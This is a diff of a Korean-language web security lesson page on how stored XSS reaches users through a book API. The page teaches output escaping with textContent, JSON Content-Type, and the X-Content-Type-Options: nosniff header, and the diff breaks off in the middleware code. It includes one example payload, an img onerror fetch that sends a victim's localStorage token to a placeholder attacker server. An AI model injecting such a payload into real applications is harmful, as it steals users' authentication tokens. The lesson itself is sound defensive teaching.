@@ -23,25 +23,25 @@
 <h1>크로스사이트 스크립트와 API</h1>
 <div class="goal"><p><strong>이 파트의 학습 목표</strong>API 응답과 파일 처리에서 생기는 입력데이터 검증 보안약점을 막을 수 있습니다.</p></div>
 
-<p class="lead">API 서버는 HTML 화면을 만들지 않는데도 크로스사이트 스크립트와 무관하지 않습니다. API가 저장하고 내준 값이 다른 사람의 화면에서 실행되는 경로를 봅니다.</p>
+<p class="lead">REST API 서버는 직접 HTML 화면을 렌더링하지 않더라도 크로스사이트 스크립트(XSS) 위협에서 자유롭지 않습니다. API가 데이터베이스에 저장하고 반환한 문자열이 클라이언트 웹 화면에서 악성 스크립트로 실행되는 전파 경로를 살펴봅니다.</p>
 
-<h2>저장형 XSS가 API를 거쳐 가는 길</h2>
-<p><strong>크로스사이트 스크립트(XSS)</strong>는 공격자가 넣은 스크립트가 다른 사용자의 브라우저에서 실행되는 공격입니다. 데이터베이스에 저장되었다가 나중에 실행되는 것을 저장형 XSS라고 합니다.</p>
+<h2>저장형 XSS가 API를 경유해 실행되는 경로</h2>
+<p><strong>크로스사이트 스크립트(XSS, Cross-Site Scripting)</strong>는 공격자가 주입한 악성 스크립트가 피해자의 웹 브라우저 컨텍스트에서 실행되는 취약점입니다. 그중 악성 스크립트가 서버 데이터베이스에 영구 저장되었다가 이후 해당 데이터를 조회하는 다른 사용자의 화면에서 실행되는 유형을 <strong>저장형 XSS(Stored XSS)</strong>라고 합니다.</p>
 <figure><svg viewBox="0 0 640 120" role="img" aria-label="공격 값은 API를 지나 화면에서 실행됩니다. 실행되는 곳은 API가 아니라 화면입니다." xmlns="http://www.w3.org/2000/svg"><defs><marker id="arr" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0 L10 5 L0 10 z" style="fill:var(--ink-soft)"/></marker></defs><rect x="10" y="30" width="140" height="70" rx="8" class="svg-box"/><text x="80.0" y="61.0" text-anchor="middle" class="svg-text">공격자</text><text x="80.0" y="81.0" text-anchor="middle" class="svg-small">제목에 스크립트</text><rect x="180" y="30" width="130" height="70" rx="8" class="svg-box"/><text x="245.0" y="61.0" text-anchor="middle" class="svg-text">도서 API</text><text x="245.0" y="81.0" text-anchor="middle" class="svg-small">그대로 저장</text><rect x="340" y="30" width="130" height="70" rx="8" class="svg-box-accent"/><text x="405.0" y="61.0" text-anchor="middle" class="svg-text">웹 화면</text><text x="405.0" y="81.0" text-anchor="middle" class="svg-small">innerHTML로 표시</text><rect x="500" y="30" width="130" height="70" rx="8" class="svg-box"/><text x="565.0" y="61.0" text-anchor="middle" class="svg-text">다른 사용자</text><text x="565.0" y="81.0" text-anchor="middle" class="svg-small">브라우저에서 실행</text><line x1="155" y1="65" x2="175" y2="65" class="svg-line" marker-end="url(#arr)"/><line x1="315" y1="65" x2="335" y2="65" class="svg-line" marker-end="url(#arr)"/><line x1="475" y1="65" x2="495" y2="65" class="svg-line" marker-end="url(#arr)"/></svg><figcaption>공격 값은 API를 지나 화면에서 실행됩니다. 실행되는 곳은 API가 아니라 화면입니다.</figcaption></figure>
 <div class="codeblock"><pre><code>POST /books  {"title": "&lt;img src=x onerror=\"fetch('https://공격자서버/?t='+localStorage.token)\"&gt;", ...}</code></pre></div>
 
-<p>이 제목을 웹 화면이 <code>element.innerHTML = book.title</code>로 넣으면, 브라우저는 제목을 HTML로 해석해 <code>onerror</code>의 스크립트를 실행합니다. 화면을 본 사용자의 토큰이 공격자에게 넘어갑니다. S5에서 토큰을 localStorage에 두면 위험하다고 한 이유입니다(S5-P18-04).</p>
+<p>프론트엔드 웹 화면이 API 응답으로 받은 <code>book.title</code>을 <code>element.innerHTML = book.title</code>처럼 HTML 마크업으로 삽입하면, 브라우저는 이를 유효한 HTML 태그로 파싱하여 <code>onerror</code> 이벤트 핸들러의 자바스크립트를 즉시 실행합니다. 그 결과 열람 중인 피해자의 인증 토큰이 공격자 서버로 유출됩니다. <strong>S5-P18-04</strong>에서 액세스 토큰을 브라우저의 <code>localStorage</code>에 보관하면 XSS 공격 시 탈취 위험이 크다고 강조한 이유가 바로 이것입니다.</p>
 
-<h2>막는 곳은 출력하는 시점</h2>
+<h2>근본 방어 지점: 데이터를 출력하는 시점의 문맥 처리</h2>
 <div class="codeblock"><span class="file">화면 코드(JavaScript)</span><pre><code>element.innerHTML = book.title;   // 위험: HTML로 해석합니다.
 element.textContent = book.title; // 안전: 글자 그대로 보여 줍니다.</code></pre></div>
 
-<p>제목에 <code>&lt;</code>가 들어간 도서도 있을 수 있으므로, API가 입력을 마음대로 지우거나 바꾸지 않습니다. 대신 값을 <strong>출력하는 곳</strong>이 그곳에 맞게 처리합니다. 화면은 글자로 넣고, React 같은 화면 도구는 기본으로 이렇게 처리합니다. 업무상 특수 문자가 필요 없는 필드라면 입력 단계에서 허용 문자를 정해 한 겹 더 막을 수 있습니다.</p>
+<p>도서 제목이나 기술 서적 설명에는 부등호(<code>&lt;</code>, <code>&gt;</code>)나 특수 기호가 정상 데이터로 포함될 수 있으므로, 백엔드 API가 입력 문자열의 특수문자를 임의로 삭제하거나 변형하지 않는 것이 원칙입니다. 대신 <strong>데이터를 최종 출력하는 클라이언트 계층</strong>에서 HTML 문맥에 맞게 이스케이프 처리해야 합니다. <code>textContent</code> 프로퍼티나 React·Vue 같은 현대 프론트엔드 프레임워크의 기본 템플릿 바인딩은 문자열을 자동으로 텍스트 노드로 안전하게 처리합니다. 다만 도메인 규칙상 특수문자가 전혀 필요 없는 식별자·이름 필드라면 API 입력 단계에서 허용 문자 정규식을 적용해 이중으로 방어할 수 있습니다.</p>
 
-<h2>API가 지킬 것: Content-Type</h2>
-<div class="table-wrap"><table><thead><tr><th>상황</th><th>위험</th><th>도서 API</th></tr></thead><tbody><tr><td>JSON을 <code>application/json</code>으로 응답</td><td>브라우저가 HTML로 실행하지 않습니다.</td><td>FastAPI의 기본값입니다.</td></tr><tr><td>사용자 값을 넣은 HTML을 응답</td><td>그대로 실행됩니다.</td><td>HTML 응답을 만들지 않습니다.</td></tr><tr><td>사용자가 올린 파일을 내 주소로 내보냄</td><td>HTML이 담긴 파일을 브라우저가 HTML로 짐작해 실행할 수 있습니다.</td><td>다음 페이지에서 막습니다.</td></tr></tbody></table></div>
+<h2>백엔드 API가 지켜야 할 방어선: Content-Type과 nosniff</h2>
+<div class="table-wrap"><table><thead><tr><th>응답 유형</th><th>잠재적 보안 위험</th><th>도서 API의 방어 원칙</th></tr></thead><tbody><tr><td>JSON 응답(<code>application/json</code>)</td><td>브라우저가 HTML 문서로 해석하지 않으므로 스크립트가 실행되지 않습니다.</td><td>FastAPI <code>JSONResponse</code>의 기본 미디어 타입입니다.</td></tr><tr><td>사용자 입력을 삽입한 HTML 직접 응답</td><td>스크립트 태그가 브라우저에서 그대로 실행됩니다.</td><td>API 서버에서 동적 HTML 페이지를 직접 렌더링하지 않습니다.</td></tr><tr><td>사용자 업로드 파일을 동일 도메인에서 서빙</td><td>HTML 코드가 숨겨진 파일을 브라우저가 HTML로 추측(Sniffing)해 실행할 수 있습니다.</td><td>다음 파트(<strong>S9-P31-02~03</strong>)에서 내용 검증과 헤더로 차단합니다.</td></tr></tbody></table></div>
 
-<p>브라우저는 응답의 Content-Type이 이상해 보이면 내용을 보고 형식을 짐작하는 경우가 있습니다(콘텐츠 스니핑). 응답마다 <code>X-Content-Type-Options: nosniff</code> 헤더를 붙여 짐작하지 말고 Content-Type을 따르라고 지시합니다.</p>
+<p>일부 브라우저는 서버가 보낸 <code>Content-Type</code> 헤더가 비어 있거나 모호할 때 응답 본문의 앞부분을 분석해 파일 형식을 임의로 추측하는 <strong>MIME 스니핑(MIME Sniffing)</strong>을 수행합니다. 모든 HTTP 응답에 <code>X-Content-Type-Options: nosniff</code> 보안 헤더를 추가하여 브라우저가 서버가 명시한 <code>Content-Type</code>을 엄격히 따르도록 강제합니다.</p>
 <div class="codeblock"><span class="file">app/main.py</span><pre><code>@app.middleware("http")
 async def add_security_headers(request: Request, call_next):
     response = await call_next(request)
